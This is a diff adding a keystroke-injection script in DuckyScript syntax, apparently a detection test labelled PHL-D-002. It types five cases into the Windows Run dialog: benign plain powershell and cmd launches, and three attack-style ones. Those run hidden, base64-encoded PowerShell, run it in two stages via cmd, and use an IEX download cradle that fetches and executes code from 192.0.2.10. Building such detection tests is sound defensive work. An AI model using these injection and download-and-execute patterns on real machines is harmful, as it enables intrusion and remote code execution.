@@ -1,0 +1,41 @@
+REM PHL-D-002 full run: the five cases in order, 40 s apart, one button press
+DELAY 3000
+REM ---- phl-p1-encoded-hidden
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -enc cwBjACAAJABlAG4AdgA6AFQARQBNAFAAXABwAGgAbAAuAHQAeAB0ACAAKABkAGEAdABlACkA
+ENTER
+DELAY 40000
+REM ---- phl-p2-download-cradle
+GUI r
+DELAY 700
+STRING powershell -nop -c "IEX (New-Object Net.WebClient).DownloadString('http://192.0.2.10/a')"
+ENTER
+DELAY 40000
+REM ---- phl-b1-plain-powershell
+GUI r
+DELAY 700
+STRING powershell
+ENTER
+DELAY 2500
+STRING exit
+ENTER
+DELAY 40000
+REM ---- phl-b2-plain-cmd
+GUI r
+DELAY 700
+STRING cmd
+ENTER
+DELAY 2000
+STRING exit
+ENTER
+DELAY 40000
+REM ---- phl-e1-two-stage
+GUI r
+DELAY 700
+STRING cmd
+ENTER
+DELAY 2000
+STRING powershell -w hidden -nop -enc cwBjACAAJABlAG4AdgA6AFQARQBNAFAAXABwAGgAbAAuAHQAeAB0ACAAKABkAGEAdABlACkA & exit
+ENTER
+DELAY 40000
